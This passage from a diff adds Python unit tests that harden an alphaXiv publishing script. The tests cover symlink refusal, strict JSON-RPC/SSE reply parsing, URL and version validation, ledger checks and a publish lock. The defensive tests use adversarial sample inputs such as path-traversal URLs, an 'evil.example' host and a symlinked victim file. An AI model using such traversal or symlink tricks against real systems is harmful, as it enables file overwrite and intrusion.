+                    mock.patch.object(ap, "upload", side_effect=AssertionError("must refuse symlinked --result first")), \
+                    contextlib.redirect_stdout(io.StringIO()):
+                with self.assertRaises(ap.Refusal):
+                    ap.main([
+                        "--root", str(root),
+                        "papers/sequel-log2-rational-subsums",
+                        "--publish",
+                        "--release", "preprint-v1.0.0",
+                        "--control-ref", control_ref,
+                        "--result", str(symlink_result),
+                    ])
+            self.assertEqual(target_victim.read_text(encoding="utf-8"), "DO NOT OVERWRITE")
+
+        # Also check write_private_text rejects mocked symlink on all platforms
+        with mock.patch.object(Path, "is_symlink", return_value=True):
+            with self.assertRaises(ap.Refusal):
+                ap.write_private_text(self.tmp / "mocked-link.json", "{}\n")
+
+
+class Finding4OutcomeAndJsonRpcHardeningTests(unittest.TestCase):
+    def setUp(self) -> None:
+        self.tmp = Path(tempfile.mkdtemp(prefix="alphaxiv_f4_"))
+        self.addCleanup(_rmtree_readonly, self.tmp)
+
+    def _resp(self, body: str):
+        class Response:
+            def __enter__(self):
+                return self
+
+            def __exit__(self, *exc):
+                return False
+
+            def read(self, _n=-1):
+                return body.encode("utf-8")
+
+        return Response()
+
+    def test_post_json_rejects_mismatched_id_duplicate_keys_and_multiple_sse_replies(self) -> None:
+        # 1. Direct JSON reply with wrong request ID
+        wrong_id = '{"jsonrpc":"2.0","id":"wrong","result":{"ok":true}}'
+        with mock.patch.object(ap.OPENER, "open", return_value=self._resp(wrong_id)):
+            with self.assertRaises(ap.Refusal):
+                ap.post_json(ap.ENDPOINT, {"jsonrpc": "2.0", "id": "req-1", "method": "tools/call"}, "secret-key")
+
+        # 2. Direct JSON reply with duplicate JSON keys
+        dup_key = '{"jsonrpc":"2.0","id":"req-1","result":{"ok":false},"result":{"ok":true}}'
+        with mock.patch.object(ap.OPENER, "open", return_value=self._resp(dup_key)):
+            with self.assertRaises(ap.Refusal):
+                ap.post_json(ap.ENDPOINT, {"jsonrpc": "2.0", "id": "req-1", "method": "tools/call"}, "secret-key")
+
+        # 3. Direct JSON reply with both result and error
+        both = '{"jsonrpc":"2.0","id":"req-1","result":{},"error":{"code":-1}}'
+        with mock.patch.object(ap.OPENER, "open", return_value=self._resp(both)):
+            with self.assertRaises(ap.Refusal):
+                ap.post_json(ap.ENDPOINT, {"jsonrpc": "2.0", "id": "req-1", "method": "tools/call"}, "secret-key")
+
+        # 4. SSE stream with two competing terminal responses for the same request ID
+        competing_sse = (
+            'event: message\ndata: {"jsonrpc":"2.0","id":"req-1","error":{"code":-1}}\n\n'
+            'event: message\ndata: {"jsonrpc":"2.0","id":"req-1","result":{"ok":true}}\n\n'
+        )
+        with mock.patch.object(ap.OPENER, "open", return_value=self._resp(competing_sse)):
+            with self.assertRaises(ap.Refusal):
+                ap.post_json(ap.ENDPOINT, {"jsonrpc": "2.0", "id": "req-1", "method": "tools/call"}, "secret-key")
+
+        # 5. SSE stream with malformed JSON event
+        bad_sse = (
+            'event: message\ndata: {broken json\n\n'
+            'event: message\ndata: {"jsonrpc":"2.0","id":"req-1","result":{"ok":true}}\n\n'
+        )
+        with mock.patch.object(ap.OPENER, "open", return_value=self._resp(bad_sse)):
+            with self.assertRaises(ap.Refusal):
+                ap.post_json(ap.ENDPOINT, {"jsonrpc": "2.0", "id": "req-1", "method": "tools/call"}, "secret-key")
+
+    def test_parse_outcome_rejects_duplicate_keys_competing_fences_and_embedded_json(self) -> None:
+        ambiguous_payloads = [
+            '{"status": "rejected", "status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}',
+            '```json\n{"status": "rejected", "status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}\n```',
+            '```json\n{malformed}\n```\n```json\n{"status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}\n```',
+            '```json\n[1, 2]\n```\n```json\n{"status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}\n```',
+            '{"status": "rejected"}\n```json\n{"status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}\n```',
+            'Error 500: failed to process {"status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}',
+            '```json\n{"status": "published", "url": "https://www.alphaxiv.org/abs/2612.x"}',
+        ]
+        for payload in ambiguous_payloads:
+            parsed = ap.parse_outcome(payload)
+            cls = ap.classify_outcome(parsed, raw_text=payload)
+            self.assertFalse(cls.accepted, f"payload must be rejected as ambiguous: {payload!r}")
+            self.assertFalse(cls.published)
+            self.assertEqual(cls.kind, "ambiguous")
+
+    def test_url_parse_errors_and_normalized_root_paths_rejected_safely(self) -> None:
+        bad_urls = [
+            "https://api.alphaxiv.org:80]/abs/2612.x",
+            "https://[::1/abs/2612.x",
+            "https://www.alphaxiv.org/",
+            "https://www.alphaxiv.org///",
+            "https://www.alphaxiv.org/.",
+            "https://www.alphaxiv.org/..",
+            "https://www.alphaxiv.org/abs/..",
+            "https://www.alphaxiv.org/%2e%2e/",
+            "https://www.alphaxiv.org/%2f",
+            "https://www.alphaxiv.org/?id=1",
+            "https://www.alphaxiv.org/#abs/2612.x",
+            "https://www.alphaxiv.org/abs/2612.x?token=secret",
+            "https://www.alphaxiv.org/abs\\2612.x",
+        ]
+        for bad_url in bad_urls:
+            # Must NEVER raise ValueError; must return False cleanly
+            self.assertFalse(ap.valid_public_url(bad_url), bad_url)
+            cls = ap.classify_outcome({"status": "published", "url": bad_url})
+            self.assertFalse(cls.accepted, bad_url)
+            self.assertFalse(cls.published, bad_url)
+            self.assertIsNone(cls.url, bad_url)
+
+    def test_transport_or_tool_error_during_publish_saves_sanitized_unknown_receipt(self) -> None:
+        paper_dir, control_ref = _make_snapshot_repo(self.tmp / "unknown_err")
+        root = paper_dir.parents[1]
+        for label, exc in (
+            ("timeout", TimeoutError("read timed out")),
+            ("refusal", ap.Refusal("HTTP 502 from https://api.alphaxiv.org (response body omitted)")),
+            ("urlerror", urllib.error.URLError("connection reset")),
+        ):
+            state_dir = root / ".git" / "alphaxiv-publish"
+            if state_dir.exists():
+                _rmtree_readonly(state_dir)
+            result_file = self.tmp / f"unknown_{label}.json"
+            out, err = io.StringIO(), io.StringIO()
+            with mock.patch.dict(os.environ, {"ALPHAXIV_API_KEY": "dummy-unknown-key-1234"}, clear=False), \
+                    mock.patch.object(ap, "upload", return_value="11112222-3333-4444-5555-666677778888"), \
+                    mock.patch.object(ap, "tool", side_effect=exc), \
+                    contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+                with self.assertRaises(ap.Refusal, msg=label) as ctx:
+                    ap.main([
+                        "--root", str(root),
+                        "papers/sequel-log2-rational-subsums",
+                        "--publish",
+                        "--release", "preprint-v1.0.0",
+                        "--control-ref", control_ref,
+                        "--result", str(result_file),
+                    ])
+            self.assertIn("unknown platform outcome", str(ctx.exception))
+            self.assertTrue(result_file.is_file(), f"must persist unknown receipt on {label}")
+            saved = json.loads(result_file.read_text(encoding="utf-8"))
+            self.assertEqual(saved["outcome"], "unknown")
+            self.assertIsNone(saved["status"])
+            self.assertIs(saved["published"], False)
+            self.assertIsNone(saved["url"])
+            self.assertNotIn("dummy-unknown-key-1234", result_file.read_text(encoding="utf-8"))
+
+
+class Finding5CanonicalRecordsAndConcurrencyTests(unittest.TestCase):
+    def setUp(self) -> None:
+        self.tmp = Path(tempfile.mkdtemp(prefix="alphaxiv_f5_"))
+        self.addCleanup(_rmtree_readonly, self.tmp)
+
+    def test_unicode_digits_and_noncanonical_versions_or_ids_rejected(self) -> None:
+        # Unicode decimal digits must NOT pass ASCII-only release/version/dir/id rules
+        for bad_tag in ("preprint-v\u0661.0.0", "manuscripts-v\uff12.0.0", "preprint-v1.\u0966.0", " preprint-v1.0.0 "):
+            self.assertFalse(ap.valid_release_tag(bad_tag), bad_tag)
+        for bad_ver in ("\u0661.0", "1.\uff10", " 1.0 ", "v1.0", "1", "", "1.0.0.0"):
+            self.assertFalse(ap.valid_version(bad_ver), bad_ver)
+        for bad_id in (" VI ", " sequel-a", "sequel-a "):
+            self.assertFalse(ap.valid_manuscript_id(bad_id), bad_id)
+
+    def test_missing_and_malformed_records_fail_closed(self) -> None:
+        # 1. Missing papers/alphaxiv-records.toml on control ref fails closed on publish
+        pdir_missing, cref_missing = _make_snapshot_repo(
+            self.tmp / "missing_ledger", control_records_toml=None
+        )
+        with self.assertRaises(ap.Refusal) as ctx:
+            ap.main([
+                "--root", str(pdir_missing.parents[1]),
+                "papers/sequel-log2-rational-subsums",
+                "--publish",
+                "--release", "preprint-v1.0.0",
+                "--control-ref", cref_missing,
+            ])
+        self.assertIn("missing", str(ctx.exception))
+
+        # 2. Malformed records fail closed (never AttributeError or silent empty ledger)
+        malformed_ledgers = [
+            ("non-list-versions", '[[record]]\nid = "VI"\nalphaxiv = "https://www.alphaxiv.org/abs/2612.x"\nversions = "1.0"\n'),
+            ("string-in-versions", '[[record]]\nid = "VI"\nalphaxiv = "https://www.alphaxiv.org/abs/2612.x"\nversions = ["1.0"]\n'),
+            ("noncanonical-id-ws", '[[record]]\nid = " VI "\nalphaxiv = "https://www.alphaxiv.org/abs/2612.x"\nversions = [{ version = "1.0" }]\n'),
+            ("noncanonical-version", '[[record]]\nid = "VI"\nalphaxiv = "https://www.alphaxiv.org/abs/2612.x"\nversions = [{ version = "bad" }]\n'),
+            ("bad-url", '[[record]]\nid = "VI"\nalphaxiv = "https://evil.example/abs/1"\nversions = [{ version = "1.0" }]\n'),
+            ("missing-versions-key", '[[record]]\nid = "VI"\nalphaxiv = "https://www.alphaxiv.org/abs/2612.x"\n'),
+            ("corrupt-toml", '[[record]\nid = "VI"\n'),
+        ]
+        for label, bad_toml in malformed_ledgers:
+            pdir, cref = _make_snapshot_repo(self.tmp / f"bad_rec_{label}", control_records_toml=bad_toml)
+            with self.assertRaises(ap.Refusal, msg=label):
+                ap.find_record("sequel-log2-rational-subsums", cref, root=pdir.parents[1], require_present=True)
+
+    def test_unhashable_disclosure_stage_values_raise_refusal_not_typeerror(self) -> None:
+        paper_dir, _ = _make_snapshot_repo(self.tmp / "unhashable_stages")
+        root = paper_dir.parents[1]
+        meta, sub = ap.load_inputs(paper_dir, None, root=root)
+        for bad_stage_val in (["ai"], {"nested": "ai"}, 123, True):
+            mutated = copy.deepcopy(sub)
+            mutated["ai_disclosure"]["stages"]["idea"] = bad_stage_val
+            with self.assertRaises(ap.Refusal, msg=repr(bad_stage_val)):
+                ap.build_request(meta, mutated, None, root=root)
+
+    def test_pending_receipt_blocks_blind_resubmission_until_reconciled(self) -> None:
+        paper_dir, control_ref = _make_snapshot_repo(self.tmp / "pending_block")
+        root = paper_dir.parents[1]
+        result1 = self.tmp / "attempt1.json"
+        result2 = self.tmp / "attempt2.json"
+
+        # First attempt returns in_review -> retained pending receipt
+        out, err = io.StringIO(), io.StringIO()
+        with mock.patch.dict(os.environ, {"ALPHAXIV_API_KEY": "dummy-pending-key-1234"}, clear=False), \
+                mock.patch.object(ap, "upload", return_value="11112222-3333-4444-5555-666677778888"), \
+                mock.patch.object(ap, "tool", return_value='{"status": "in_review"}'), \
+                contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+            ap.main([
+                "--root", str(root),
+                "papers/sequel-log2-rational-subsums",
+                "--publish",
+                "--release", "preprint-v1.0.0",
+                "--control-ref", control_ref,
+                "--result", str(result1),
+            ])
+
+        # Second attempt without reconciling MUST fail before upload() or tool() is ever called
+        with mock.patch.dict(os.environ, {"ALPHAXIV_API_KEY": "dummy-pending-key-1234"}, clear=False), \
+                mock.patch.object(ap, "upload", side_effect=AssertionError("must not upload while pending receipt exists")), \
+                mock.patch.object(ap, "tool", side_effect=AssertionError("must not publish while pending receipt exists")), \
+                contextlib.redirect_stdout(io.StringIO()):
+            with self.assertRaises(ap.Refusal) as ctx:
+                ap.main([
+                    "--root", str(root),
+                    "papers/sequel-log2-rational-subsums",
+                    "--publish",
+                    "--release", "preprint-v1.0.0",
+                    "--control-ref", control_ref,
+                    "--result", str(result2),
+                ])
+        self.assertIn("unreconciled pending submission receipt", str(ctx.exception))
+
+    def test_concurrent_publish_attempts_are_serialized_by_lock(self) -> None:
+        paper_dir, control_ref = _make_snapshot_repo(self.tmp / "lock_test")
+        root = paper_dir.parents[1]
+        _, _, common_git_dir = ap.verify_git_repo(root)
+
+        with ap.publish_lock(common_git_dir):
+            with mock.patch.dict(os.environ, {"ALPHAXIV_API_KEY": "dummy-lock-key-1234"}, clear=False), \
+                    mock.patch.object(ap, "upload", side_effect=AssertionError("must not upload while lock is held")), \
+                    contextlib.redirect_stdout(io.StringIO()):
+                with self.assertRaises(ap.Refusal) as ctx:
+                    ap.main([
+                        "--root", str(root),
+                        "papers/sequel-log2-rational-subsums",
+                        "--publish",
+                        "--release", "preprint-v1.0.0",
+                        "--control-ref", control_ref,
+                    ])
+            self.assertIn("already in progress", str(ctx.exception))
 
 
 if __name__ == "__main__":
